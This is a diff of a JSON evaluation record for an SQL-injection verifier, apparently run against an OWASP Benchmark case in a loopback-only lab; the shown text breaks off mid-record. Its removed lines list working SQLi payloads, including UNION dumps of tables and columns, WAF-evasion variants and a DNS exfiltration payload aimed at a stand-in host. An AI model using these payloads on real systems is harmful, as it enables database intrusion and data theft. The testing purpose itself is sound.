@@ -1,143 +1,139 @@
 {
-  "attack_catalog": {
-    "exact_payload_overlap": [
+  "format": "compact-evaluation-v1",
+  "privacy": "Local paths use <repo> and <local-tmp>. Raw stdout, command traces, SQL bodies, and tokens are omitted; original observations and source hashes remain authentic in the archived raw input.",
+  "raw_capture_sha256": "920b9344170ad7ef751c504b257f33c67fdf1371f7c1002350166611d927e70c",
+  "schema_version": "1.0.0",
+  "evaluation_kind": "directed-real-verifier-single-official-positive",
+  "status": "completed",
+  "valid_measurement": true,
+  "unclassified": [],
+  "case": {
+    "category": "sqli",
+    "cwe": 89,
+    "expected_vulnerable": true,
+    "labels_sha256": "1809f6a690c6cf7dd6685df6ebe2eef8fe3ca93d19a7ca0ce45987ca4f5d78e1",
+    "outcome": "confirmed_labelled_positive",
+    "selection_basis": "official expectedresults-1.2.csv row only",
+    "source_commit": "67d02cba2a29c55ad04dc8f721a178b96cc51204",
+    "target_java_source_read": false,
+    "test_id": "BenchmarkTest00026",
+    "verifier_confirmed": true
+  },
+  "frozen_container": {
+    "benchmark_commit": "67d02cba2a29c55ad04dc8f721a178b96cc51204",
+    "benchmark_mode": "intentionally-vulnerable-loopback-lab-only",
+    "config_image": "lasr/owasp-benchmark:67d02cba",
+    "hsqldb_version": "2.7.4",
+    "image_id": "sha256:3421d2ff371c558c6027ecaf9328926d807b488e22aafab09daae9ce031a94aa",
+    "name": "lasr-owasp-frozen",
+    "network_mode": "host",
+    "running": true,
+    "tomcat_version": "9.0.124"
+  },
+  "invocation_executed": true,
+  "readiness": {
+    "attempts": [
       {
-        "builtin_id": "sqli.error.5",
-        "catalog_ids": [
-          "catalog-0443"
-        ],
-        "payload": "' OR '1'='1"
-      },
-      {
-        "builtin_id": "sqli.wafeval.versioned.true",
-        "catalog_ids": [
-          "catalog-0415"
-        ],
-        "payload": "'/*!50000OR*/'1'='1'-- -"
-      },
-      {
-        "builtin_id": "sqli.oob.dns",
-        "catalog_ids": [
-          "catalog-0421"
-        ],
-        "payload": "' OR LOAD_FILE(CONCAT(CHAR(92),CHAR(92),DATABASE(),'.oob.example.invalid/',CHAR(120)))-- -"
+        "attempt": 1,
+        "body_byte_length": 19,
+        "body_excerpt": "Your results are: \n",
+        "body_sha256": "1cdbd040685486d4bc9276630d62ea3bf9eefb5b924001690d91125ca4c8b2d0",
+        "content_type": "text/html;charset=UTF-8",
+        "elapsed_ms": 384,
+        "final_method": "GET",
+        "final_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=x",
+        "redirect_chain": [],
+        "request_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=x",
+        "retries_used": 0,
+        "status": 200,
+        "truncated": false,
+        "waf_blocked": false
       }
     ],
+    "ready": true
+  },
+  "target": {
+    "intent_scope": [
+      "https://localhost:8443"
+    ],
+    "run_scope": [
+      "https://localhost:8443"
+    ],
+    "url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026"
+  },
+  "tls": {
+    "ca_file": "<local-tmp>/lasr-owasp-tls/ca-bundle.pem",
+    "ca_sha256": "1de95c385cb7d54aea41c301b15e73cc727282abc3982dbcd406457e06e3fd5a",
+    "verification_disabled": false
+  },
+  "validation": {
+    "all_requests_forwarded_lab_ca": true,
+    "all_requests_have_frozen_run_and_intent_scope": true,
+    "all_requests_https_loopback": true,
+    "all_returned_probes_linked_to_real_requests": true,
+    "confirmed_matches_findings": true,
+    "finding_count_matches": true,
+    "generator_call_is_builtin_sqli": true,
+    "one_baseline_plus_candidates_observed": true,
+    "probe_cap_respected": true
+  },
+  "false_positive_measurement": {
+    "performed": false,
+    "reason": "No safe labelled negative case was run; no FPR is claimed."
+  },
+  "metrics_not_computed": [
+    "precision",
+    "recall",
+    "false_positive_rate",
+    "OWASP_suite_score"
+  ],
+  "integration_blockers": [],
+  "attack_catalog": {
     "live_explicit_package_evaluation_performed": false,
     "overlap_is_not_consumption_evidence": true,
-    "path": "/home/amen/Downloads/opencodejb/LASR-ground-truth-expansion/src/lasr/data/attack_catalog.json",
-    "queried_sql_ids": [
-      "catalog-0404",
-      "catalog-0405",
-      "catalog-0406",
-      "catalog-0407",
-      "catalog-0408",
-      "catalog-0409",
-      "catalog-0410",
-      "catalog-0411",
-      "catalog-0412",
-      "catalog-0413",
-      "catalog-0414",
-      "catalog-0415",
-      "catalog-0416",
-      "catalog-0417",
-      "catalog-0418",
-      "catalog-0419",
-      "catalog-0420",
-      "catalog-0421",
-      "catalog-0422",
-      "catalog-0423",
-      "catalog-0424",
-      "catalog-0425",
-      "catalog-0426",
-      "catalog-0427",
-      "catalog-0428",
-      "catalog-0429",
-      "catalog-0430",
-      "catalog-0431",
-      "catalog-0432",
-      "catalog-0433",
-      "catalog-0434",
-      "catalog-0435",
-      "catalog-0436",
-      "catalog-0437",
-      "catalog-0438",
-      "catalog-0439",
-      "catalog-0440",
-      "catalog-0441",
-      "catalog-0442",
-      "catalog-0443",
-      "catalog-0444",
-      "catalog-0445",
-      "catalog-0446",
-      "catalog-0447",
-      "catalog-0448",
-      "catalog-0449",
-      "catalog-0450",
-      "catalog-0451",
-      "catalog-0452",
-      "catalog-0453",
-      "catalog-0454",
-      "catalog-0455",
-      "catalog-0456",
-      "catalog-0457",
-      "catalog-0458",
-      "catalog-0459",
-      "catalog-0460",
-      "catalog-0461",
-      "catalog-0462",
-      "catalog-0463",
-      "catalog-0464",
-      "catalog-0465",
-      "catalog-0466",
-      "catalog-0467",
-      "catalog-0468",
-      "catalog-0469",
-      "catalog-0470",
-      "catalog-0471",
-      "catalog-0472",
-      "catalog-0473",
-      "catalog-0474",
-      "catalog-0475",
-      "catalog-0476",
-      "catalog-0477",
-      "catalog-0478",
-      "catalog-0479",
-      "catalog-0480",
-      "catalog-0481",
-      "catalog-0482",
-      "catalog-0483",
-      "catalog-0484",
-      "catalog-0485",
-      "catalog-0486",
-      "catalog-0487",
-      "catalog-0488",
-      "catalog-0489",
-      "catalog-0490",
-      "catalog-0491",
-      "catalog-0492",
-      "catalog-0493",
-      "catalog-0494",
-      "catalog-0495",
-      "catalog-0496",
-      "catalog-0497",
-      "catalog-0498",
-      "catalog-0499",
-      "catalog-0500",
-      "catalog-0501",
-      "catalog-0502",
-      "catalog-0503",
-      "catalog-0504",
-      "catalog-0505",
-      "catalog-0506"
-    ],
-    "reason": "verify_sqli supports optional payload_package. This run used the built-in generator, not automatic catalog import.",
+    "path": "<repo>/src/lasr/data/attack_catalog.json",
     "sha256": "e538a7959d90a44861029dfec6b0ac33f389f724a6e1fb71e312a8290909916d",
     "sqli_entry_count": 103,
     "verifier_or_generator_imports_attack_catalog": false
   },
-  "benchmark_root": "/tmp/benchmark-java",
   "candidate_selection": {
+    "source": "verify_sqli -> lasr.exploit_payloads.generate_payloads",
+    "generated_entry_count": 23,
+    "generated_families": {
+      "boolean": {
+        "kind": "confirm",
+        "when": "true/false differential pair confirms injection without an output channel"
+      },
+      "error": {
+        "kind": "diagnostic",
+        "when": "cheap syntax probe; identifies dialect/reflection, not proof alone"
+      },
+      "oob": {
+        "kind": "confirm",
+        "when": "out-of-band callback confirms blind execution (collaborator required)"
+      },
+      "time": {
+        "kind": "confirm",
+        "when": "blind confirmation via delay differential"
+      },
+      "union": {
+        "kind": "confirm",
+        "when": "extract data when query output is reflected"
+      },
+      "waf_evasion": {
+        "kind": "diagnostic",
+        "when": "parser-differential variants when the baseline probe is WAF-blocked (403/challenge); a pass after a block proves a WAF/backend parsing discrepancy - then confirm with boolean/time"
+      }
+    },
+    "selection_stages": [
+      "baseline first (not counted in probes)",
+      "error entries until SQL error or cap",
+      "primary boolean pairs",
+      "time entry until delay or cap",
+      "WAF-evasion pairs only after a WAF signal and no confirmation",
+      "UNION entries with a derived all-NULL control until output or cap"
+    ],
+    "payload_package_public_parameter_supported": true,
     "dispatch": [
       {
         "candidate_id": "sqli.error.0",
@@ -277,255 +273,6 @@
         "technique": "oob"
       }
     ],
-    "entries": [
-      {
-        "context": "string parameter",
-        "id": "sqli.error.0",
-        "label": "SQL syntax / error probe",
-        "payload": "'",
-        "technique": "error",
-        "verify": "dbms_error_signature"
-      },
-      {
-        "context": "string parameter",
-        "id": "sqli.error.1",
-        "label": "SQL syntax / error probe",
-        "payload": "\"",
-        "technique": "error",
-        "verify": "dbms_error_signature"
-      },
-      {
-        "context": "string parameter",
-        "id": "sqli.error.2",
-        "label": "SQL syntax / error probe",
-        "payload": "')",
-        "technique": "error",
-        "verify": "dbms_error_signature"
-      },
-      {
-        "context": "string parameter",
-        "id": "sqli.error.3",
-        "label": "SQL syntax / error probe",
-        "payload": "1'",
-        "technique": "error",
-        "verify": "dbms_error_signature"
-      },
-      {
-        "context": "string parameter",
-        "id": "sqli.error.4",
-        "label": "SQL syntax / error probe",
-        "payload": "1\"",
-        "technique": "error",
-        "verify": "dbms_error_signature"
-      },
-      {
-        "context": "string parameter",
-        "id": "sqli.error.5",
-        "label": "SQL syntax / error probe",
-        "payload": "' OR '1'='1",
-        "technique": "error",
-        "verify": "dbms_error_signature"
-      },
-      {
-        "context": "string parameter",
-        "id": "sqli.boolean.true",
-        "label": "boolean TRUE condition",
-        "pair": "sqli.boolean",
-        "payload": "' AND '1'='1'-- -",
-        "technique": "boolean",
-        "verify": "boolean_diff"
-      },
-      {
-        "context": "string parameter",
-        "id": "sqli.boolean.false",
-        "label": "boolean FALSE condition",
-        "pair": "sqli.boolean",
-        "payload": "' AND '1'='2'-- -",
-        "technique": "boolean",
-        "verify": "boolean_diff"
-      },
-      {
-        "context": "numeric parameter",
-        "id": "sqli.boolean.num.true",
-        "label": "numeric boolean TRUE",
-        "pair": "sqli.boolean.num",
-        "payload": "1 AND 1=1-- -",
-        "technique": "boolean",
-        "verify": "boolean_diff"
-      },
-      {
-        "context": "numeric parameter",
-        "id": "sqli.boolean.num.false",
-        "label": "numeric boolean FALSE",
-        "pair": "sqli.boolean.num",
-        "payload": "1 AND 1=2-- -",
-        "technique": "boolean",
-        "verify": "boolean_diff"
-      },
-      {
-        "context": "string parameter",
-        "delay": 2.5,
-        "id": "sqli.time",
-        "label": "time-based SLEEP(2.5)",
-        "payload": "' AND SLEEP(2.5)-- -",
-        "technique": "time",
-        "verify": "time_delay"
-      },
-      {
-        "context": "string parameter",
-        "id": "sqli.union.dump",
-        "label": "UNION dump of custom/version query",
-        "payload": "' UNION SELECT @@version,NULL,NULL,NULL-- -",
-        "query": "@@version",
-        "technique": "union",
-        "verify": "union_output"
-      },
-      {
-        "context": "string parameter",
-        "id": "sqli.union.user",
-        "label": "UNION dump user",
-        "payload": "' UNION SELECT CURRENT_USER(),NULL,NULL,NULL-- -",
-        "query": "user",
-        "technique": "union",
-        "verify": "union_output"
-      },
-      {
-        "context": "string parameter",
-        "id": "sqli.union.database",
-        "label": "UNION dump database",
-        "payload": "' UNION SELECT DATABASE(),NULL,NULL,NULL-- -",
-        "query": "database",
-        "technique": "union",
-        "verify": "union_output"
-      },
-      {
-        "context": "string parameter",
-        "id": "sqli.union.tables",
-        "label": "UNION dump tables",
-        "payload": "' UNION SELECT (SELECT GROUP_CONCAT(table_name) FROM information_schema.tables WHERE table_schema=DATABASE()),NULL,NULL,NULL-- -",
-        "query": "tables",
-        "technique": "union",
-        "verify": "union_output"
-      },
-      {
-        "context": "string parameter",
-        "id": "sqli.union.columns",
-        "label": "UNION dump columns",
-        "payload": "' UNION SELECT (SELECT GROUP_CONCAT(column_name) FROM information_schema.columns WHERE table_name=CHAR(117,115,101,114,115)),NULL,NULL,NULL-- -",
-        "query": "columns",
-        "technique": "union",
-        "verify": "union_output"
-      },
-      {
-        "context": "string parameter",
-        "id": "sqli.wafeval.comment.true",
-        "label": "comment-as-whitespace boolean TRUE",
-        "pair": "sqli.wafeval.boolean",
-        "payload": "'/**/OR/**/'1'='1'-- -",
-        "technique": "waf_evasion",
-        "verify": "boolean_diff"
-      },
-      {
-        "context": "string parameter",
-        "id": "sqli.wafeval.comment.false",
-        "label": "comment-as-whitespace boolean FALSE",
-        "pair": "sqli.wafeval.boolean",
-        "payload": "'/**/OR/**/'1'='2'-- -",
-        "technique": "waf_evasion",
-        "verify": "boolean_diff"
-      },
-      {
-        "context": "string parameter",
-        "id": "sqli.wafeval.nested.true",
-        "label": "nested-keyword boolean TRUE",
-        "pair": "sqli.wafeval.nested",
-        "payload": "' OORR '1'='1'-- -",
-        "technique": "waf_evasion",
-        "verify": "boolean_diff"
-      },
-      {
-        "context": "string parameter",
-        "id": "sqli.wafeval.nested.false",
-        "label": "nested-keyword boolean FALSE",
-        "pair": "sqli.wafeval.nested",
-        "payload": "' OORR '1'='2'-- -",
-        "technique": "waf_evasion",
-        "verify": "boolean_diff"
-      },
-      {
-        "context": "string parameter",
-        "id": "sqli.wafeval.versioned.true",
-        "label": "versioned-comment boolean TRUE",
-        "pair": "sqli.wafeval.versioned",
-        "payload": "'/*!50000OR*/'1'='1'-- -",
-        "technique": "waf_evasion",
-        "verify": "boolean_diff"
-      },
-      {
-        "context": "string parameter",
-        "id": "sqli.wafeval.versioned.false",
-        "label": "versioned-comment boolean FALSE",
-        "pair": "sqli.wafeval.versioned",
-        "payload": "'/*!50000OR*/'1'='2'-- -",
-        "technique": "waf_evasion",
-        "verify": "boolean_diff"
-      },
-      {
-        "context": "string parameter",
-        "id": "sqli.oob.dns",
-        "label": "OOB DNS exfiltration via LOAD_FILE UNC path",
-        "payload": "' OR LOAD_FILE(CONCAT(CHAR(92),CHAR(92),DATABASE(),'.oob.example.invalid/',CHAR(120)))-- -",
-        "technique": "oob",
-        "verify": "oob_callback"
-      }
-    ],
-    "generated_entry_count": 23,
-    "generated_families": {
-      "boolean": {
-        "kind": "confirm",
-        "when": "true/false differential pair confirms injection without an output channel"
-      },
-      "error": {
-        "kind": "diagnostic",
-        "when": "cheap syntax probe; identifies dialect/reflection, not proof alone"
-      },
-      "oob": {
-        "kind": "confirm",
-        "when": "out-of-band callback confirms blind execution (collaborator required)"
-      },
-      "time": {
-        "kind": "confirm",
-        "when": "blind confirmation via delay differential"
-      },
-      "union": {
-        "kind": "confirm",
-        "when": "extract data when query output is reflected"
-      },
-      "waf_evasion": {
-        "kind": "diagnostic",
-        "when": "parser-differential variants when the baseline probe is WAF-blocked (403/challenge); a pass after a block proves a WAF/backend parsing discrepancy - then confirm with boolean/time"
-      }
-    },
-    "invocation_args": [
-      "sqli"
-    ],
-    "invocation_kwargs": {
-      "columns": 4,
-      "dbms": "mysql",
-      "delay": 2.5,
-      "marker": "lasr87e69f4b",
-      "union_query": ""
-    },
-    "payload_package_public_parameter_supported": true,
-    "selection_stages": [
-      "baseline first (not counted in probes)",
-      "error entries until SQL error or cap",
-      "primary boolean pairs",
-      "time entry until delay or cap",
-      "WAF-evasion pairs only after a WAF signal and no confirmation",
-      "UNION entries with a derived all-NULL control until output or cap"
-    ],
-    "source": "verify_sqli -> lasr.exploit_payloads.generate_payloads",
     "unrequested_candidates": [
       "sqli.error.1",
       "sqli.error.2",
@@ -541,1051 +288,185 @@
       "sqli.oob.dns"
     ]
   },
-  "case": {
-    "category": "sqli",
-    "cwe": 89,
-    "expected_vulnerable": true,
-    "labels_sha256": "1809f6a690c6cf7dd6685df6ebe2eef8fe3ca93d19a7ca0ce45987ca4f5d78e1",
-    "outcome": "confirmed_labelled_positive",
-    "selection_basis": "official expectedresults-1.2.csv row only",
-    "source_commit": "67d02cba2a29c55ad04dc8f721a178b96cc51204",
-    "target_java_source_read": false,
-    "test_id": "BenchmarkTest00026",
-    "verifier_confirmed": true
-  },
-  "data_path_diagnostics": {
-    "http_500_probes_are_not_negative_controls": true,
-    "time_or_union_findings": [],
-    "time_probes": [
-      {
-        "body_bytes": 6802,
-        "delta_ms": -6,
-        "elapsed_ms": 46,
-        "payload": "' AND SLEEP(2.5)-- -",
-        "probe": "sqli.time",
-        "status": 500,
-        "threshold_ms": 1500
-      }
-    ],
-    "union_null_control_statuses": [
-      500,
-      500,
-      500,
-      500,
-      500
-    ],
-    "union_probes": [
-      {
-        "body_bytes": 6711,
-        "elapsed_ms": 48,
-        "payload": "' UNION SELECT @@version,NULL,NULL,NULL-- -",
-        "probe": "sqli.union.dump",
-        "status": 500
-      },
-      {
-        "body_bytes": 6746,
-        "elapsed_ms": 50,
-        "payload": "' UNION SELECT CURRENT_USER(),NULL,NULL,NULL-- -",
-        "probe": "sqli.union.user",
-        "status": 500
-      },
-      {
-        "body_bytes": 6774,
-        "elapsed_ms": 49,
-        "payload": "' UNION SELECT DATABASE(),NULL,NULL,NULL-- -",
-        "probe": "sqli.union.database",
-        "status": 500
-      },
-      {
-        "body_bytes": 7026,
-        "elapsed_ms": 65,
-        "payload": "' UNION SELECT (SELECT GROUP_CONCAT(table_name) FROM information_schema.tables WHERE table_schema=DATABASE()),NULL,NULL,NULL-- -",
-        "probe": "sqli.union.tables",
-        "status": 500
-      },
-      {
-        "body_bytes": 7056,
-        "elapsed_ms": 80,
-        "payload": "' UNION SELECT (SELECT GROUP_CONCAT(column_name) FROM information_schema.columns WHERE table_name=CHAR(117,115,101,114,115)),NULL,NULL,NULL-- -",
-        "probe": "sqli.union.columns",
-        "status": 500
-      }
-    ]
-  },
-  "data_probe_miss_diagnostics": [],
-  "evaluation_kind": "directed-real-verifier-single-official-positive",
-  "false_positive_measurement": {
-    "performed": false,
-    "reason": "No safe labelled negative case was run; no FPR is claimed."
-  },
-  "frozen_container": {
-    "benchmark_commit": "67d02cba2a29c55ad04dc8f721a178b96cc51204",
-    "benchmark_mode": "intentionally-vulnerable-loopback-lab-only",
-    "config_image": "lasr/owasp-benchmark:67d02cba",
-    "hsqldb_version": "2.7.4",
-    "image_id": "sha256:3421d2ff371c558c6027ecaf9328926d807b488e22aafab09daae9ce031a94aa",
-    "name": "lasr-owasp-frozen",
-    "network_mode": "host",
-    "running": true,
-    "tomcat_version": "9.0.124"
-  },
   "function": {
     "lab_tls_ca_file_supported": true,
     "module": "lasr.exploit_verifier",
     "payload_package_supported": true,
     "qualname": "verify_sqli",
     "signature": "(*, url: 'str', parameter: 'str', run_scope: 'Sequence[str]', intent_scope: 'Sequence[str] | None' = None, inject_in: 'str' = 'query', method: 'str' = '', headers: 'Mapping[str, Any] | None' = None, body: 'str | None' = None, json_body: 'Any' = None, body_template: 'str' = '', content_type: 'str' = '', dbms: 'str' = 'mysql', columns: 'int' = 4, union_query: 'str' = '', delay: 'float' = 2.5, baseline_value: 'str' = '1', max_payloads: 'int' = 16, timeout: 'float' = 10.0, max_bytes: 'int' = 262144, parse_scope_entry: 'Any' = None, normalize_scope_path: 'Any' = None, network_guard: 'NetworkGuard | None' = None, lab_tls_ca_file: 'str | None' = None, payload_package: 'Sequence[Mapping[str, Any]] | None' = None) -> 'dict[str, Any]'",
-    "source_path": "/home/amen/Downloads/opencodejb/LASR-ground-truth-expansion/src/lasr/exploit_verifier.py",
     "source_sha256": "c7dc973f68943c5d6d0698295988ed89e3ba474b7f1098aec0f5c2b611de0820"
   },
-  "integration_blockers": [],
-  "invocation": {
-    "callable": "lasr.exploit_verifier.verify_sqli",
-    "kwargs": {
-      "baseline_value": "1",
-      "columns": 4,
-      "dbms": "mysql",
-      "delay": 2.5,
-      "inject_in": "query",
-      "intent_scope": [
-        "https://localhost:8443"
-      ],
-      "lab_tls_ca_file": "/tmp/lasr-owasp-tls/ca-bundle.pem",
-      "max_bytes": 262144,
-      "max_payloads": 16,
-      "method": "GET",
-      "parameter": "BenchmarkTest00026",
-      "run_scope": [
-        "https://localhost:8443"
-      ],
-      "timeout": 10.0,
-      "url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026"
-    }
-  },
-  "invocation_executed": true,
-  "metrics_not_computed": [
-    "precision",
-    "recall",
-    "false_positive_rate",
-    "OWASP_suite_score"
-  ],
-  "readiness": {
-    "attempts": [
-      {
-        "attempt": 1,
-        "body_byte_length": 19,
-        "body_excerpt": "Your results are: \n",
-        "body_sha256": "1cdbd040685486d4bc9276630d62ea3bf9eefb5b924001690d91125ca4c8b2d0",
-        "content_type": "text/html;charset=UTF-8",
-        "elapsed_ms": 384,
-        "final_method": "GET",
-        "final_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=x",
-        "redirect_chain": [],
-        "request_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=x",
-        "retries_used": 0,
-        "status": 200,
-        "truncated": false,
-        "waf_blocked": false
-      }
-    ],
-    "ready": true
-  },
-  "request_chain": [
+  "request_chain_count": 17,
+  "request_chain_observations": [
     {
-      "candidate_ids": [],
-      "injected_parameter_value": "1",
-      "probe_links": [],
-      "request": {
-        "body": null,
-        "body_base64": null,
-        "headers": {},
-        "intent_scope": [
-          "https://localhost:8443"
-        ],
-        "json_body": null,
-        "lab_tls_ca_file": "/tmp/lasr-owasp-tls/ca-bundle.pem",
-        "max_bytes": 262144,
-        "method": "GET",
-        "retries": 0,
-        "run_scope": [
-          "https://localhost:8443"
-        ],
-        "timeout": 10.0,
-        "url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=1"
-      },
       "request_index": 0,
-      "response": {
-        "body_byte_length": 19,
-        "body_excerpt": "Your results are: \n",
-        "body_sha256": "1cdbd040685486d4bc9276630d62ea3bf9eefb5b924001690d91125ca4c8b2d0",
-        "content_type": "text/html;charset=UTF-8",
-        "elapsed_ms": 52,
-        "final_method": "GET",
-        "final_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=1",
-        "redirect_chain": [],
-        "request_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=1",
-        "retries_used": 0,
-        "status": 200,
-        "truncated": false,
-        "waf_blocked": false
-      },
-      "role": "baseline"
+      "role": "baseline",
+      "candidate_ids": [],
+      "probe_links": []
     },
     {
+      "request_index": 1,
+      "role": "generated_candidate",
       "candidate_ids": [
         "sqli.error.0"
       ],
-      "injected_parameter_value": "'",
       "probe_links": [
         0
-      ],
-      "request": {
-        "body": null,
-        "body_base64": null,
-        "headers": {},
-        "intent_scope": [
-          "https://localhost:8443"
-        ],
-        "json_body": null,
-        "lab_tls_ca_file": "/tmp/lasr-owasp-tls/ca-bundle.pem",
-        "max_bytes": 262144,
-        "method": "GET",
-        "retries": 0,
-        "run_scope": [
-          "https://localhost:8443"
-        ],
-        "timeout": 10.0,
-        "url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27"
-      },
-      "request_index": 1,
-      "response": {
-        "body_byte_length": 6675,
-        "body_excerpt": "<!doctype html><html lang=\"en\"><head><title>HTTP Status 500 \u2013 Internal Server Error</title><style type=\"text/css\">body {font-family:Tahoma,Arial,sans-serif;} h1, h2, h3, b {color:white;background-color:#525D76;} h1 {font-size:22px;} h2 {font-size:16px;} h3 {font-size:14px;} p {font-size:12px;} a {color:black;} .line {height:1px;background-color:#525D76;border:none;}</style></head><body><h1>HTTP St",
-        "body_sha256": "3ee13da49b5f27dbfc35d9b863774e25f92d13a8d46579fe2ff9f09a34a7abfe",
-        "content_type": "text/html;charset=utf-8",
-        "elapsed_ms": 71,
-        "final_method": "GET",
-        "final_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27",
-        "redirect_chain": [],
-        "request_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27",
-        "retries_used": 0,
-        "status": 500,
-        "truncated": false,
-        "waf_blocked": false
-      },
-      "role": "generated_candidate"
+      ]
     },
     {
+      "request_index": 2,
+      "role": "generated_candidate",
       "candidate_ids": [
         "sqli.boolean.true"
       ],
-      "injected_parameter_value": "' AND '1'='1'-- -",
       "probe_links": [
         1
-      ],
-      "request": {
-        "body": null,
-        "body_base64": null,
-        "headers": {},
-        "intent_scope": [
-          "https://localhost:8443"
-        ],
-        "json_body": null,
-        "lab_tls_ca_file": "/tmp/lasr-owasp-tls/ca-bundle.pem",
-        "max_bytes": 262144,
-        "method": "GET",
-        "retries": 0,
-        "run_scope": [
-          "https://localhost:8443"
-        ],
-        "timeout": 10.0,
-        "url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27%20AND%20%271%27%3D%271%27--%20-"
-      },
-      "request_index": 2,
-      "response": {
-        "body_byte_length": 19,
-        "body_excerpt": "Your results are: \n",
-        "body_sha256": "1cdbd040685486d4bc9276630d62ea3bf9eefb5b924001690d91125ca4c8b2d0",
-        "content_type": "text/html;charset=UTF-8",
-        "elapsed_ms": 39,
-        "final_method": "GET",
-        "final_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27+AND+%271%27%3D%271%27--+-",
-        "redirect_chain": [],
-        "request_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27+AND+%271%27%3D%271%27--+-",
-        "retries_used": 0,
-        "status": 200,
-        "truncated": false,
-        "waf_blocked": false
-      },
-      "role": "generated_candidate"
+      ]
     },
     {
+      "request_index": 3,
+      "role": "generated_candidate",
       "candidate_ids": [
         "sqli.boolean.false"
       ],
-      "injected_parameter_value": "' AND '1'='2'-- -",
       "probe_links": [
         2
-      ],
-      "request": {
-        "body": null,
-        "body_base64": null,
-        "headers": {},
-        "intent_scope": [
-          "https://localhost:8443"
-        ],
-        "json_body": null,
-        "lab_tls_ca_file": "/tmp/lasr-owasp-tls/ca-bundle.pem",
-        "max_bytes": 262144,
-        "method": "GET",
-        "retries": 0,
-        "run_scope": [
-          "https://localhost:8443"
-        ],
-        "timeout": 10.0,
-        "url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27%20AND%20%271%27%3D%272%27--%20-"
-      },
-      "request_index": 3,
-      "response": {
-        "body_byte_length": 19,
-        "body_excerpt": "Your results are: \n",
-        "body_sha256": "1cdbd040685486d4bc9276630d62ea3bf9eefb5b924001690d91125ca4c8b2d0",
-        "content_type": "text/html;charset=UTF-8",
-        "elapsed_ms": 47,
-        "final_method": "GET",
-        "final_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27+AND+%271%27%3D%272%27--+-",
-        "redirect_chain": [],
-        "request_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27+AND+%271%27%3D%272%27--+-",
-        "retries_used": 0,
-        "status": 200,
-        "truncated": false,
-        "waf_blocked": false
-      },
-      "role": "generated_candidate"
+      ]
     },
     {
+      "request_index": 4,
+      "role": "generated_candidate",
       "candidate_ids": [
         "sqli.boolean.num.true"
       ],
-      "injected_parameter_value": "1 AND 1=1-- -",
       "probe_links": [
         3
-      ],
-      "request": {
-        "body": null,
-        "body_base64": null,
-        "headers": {},
-        "intent_scope": [
-          "https://localhost:8443"
-        ],
-        "json_body": null,
-        "lab_tls_ca_file": "/tmp/lasr-owasp-tls/ca-bundle.pem",
-        "max_bytes": 262144,
-        "method": "GET",
-        "retries": 0,
-        "run_scope": [
-          "https://localhost:8443"
-        ],
-        "timeout": 10.0,
-        "url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=1%20AND%201%3D1--%20-"
-      },
-      "request_index": 4,
-      "response": {
-        "body_byte_length": 19,
-        "body_excerpt": "Your results are: \n",
-        "body_sha256": "1cdbd040685486d4bc9276630d62ea3bf9eefb5b924001690d91125ca4c8b2d0",
-        "content_type": "text/html;charset=UTF-8",
-        "elapsed_ms": 29,
-        "final_method": "GET",
-        "final_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=1+AND+1%3D1--+-",
-        "redirect_chain": [],
-        "request_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=1+AND+1%3D1--+-",
-        "retries_used": 0,
-        "status": 200,
-        "truncated": false,
-        "waf_blocked": false
-      },
-      "role": "generated_candidate"
+      ]
     },
     {
+      "request_index": 5,
+      "role": "generated_candidate",
       "candidate_ids": [
         "sqli.boolean.num.false"
       ],
-      "injected_parameter_value": "1 AND 1=2-- -",
       "probe_links": [
         4
-      ],
-      "request": {
-        "body": null,
-        "body_base64": null,
-        "headers": {},
-        "intent_scope": [
-          "https://localhost:8443"
-        ],
-        "json_body": null,
-        "lab_tls_ca_file": "/tmp/lasr-owasp-tls/ca-bundle.pem",
-        "max_bytes": 262144,
-        "method": "GET",
-        "retries": 0,
-        "run_scope": [
-          "https://localhost:8443"
-        ],
-        "timeout": 10.0,
-        "url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=1%20AND%201%3D2--%20-"
-      },
-      "request_index": 5,
-      "response": {
-        "body_byte_length": 19,
-        "body_excerpt": "Your results are: \n",
-        "body_sha256": "1cdbd040685486d4bc9276630d62ea3bf9eefb5b924001690d91125ca4c8b2d0",
-        "content_type": "text/html;charset=UTF-8",
-        "elapsed_ms": 37,
-        "final_method": "GET",
-        "final_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=1+AND+1%3D2--+-",
-        "redirect_chain": [],
-        "request_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=1+AND+1%3D2--+-",
-        "retries_used": 0,
-        "status": 200,
-        "truncated": false,
-        "waf_blocked": false
-      },
-      "role": "generated_candidate"
+      ]
     },
     {
+      "request_index": 6,
+      "role": "generated_candidate",
       "candidate_ids": [
         "sqli.time"
       ],
-      "injected_parameter_value": "' AND SLEEP(2.5)-- -",
       "probe_links": [
         5
-      ],
-      "request": {
-        "body": null,
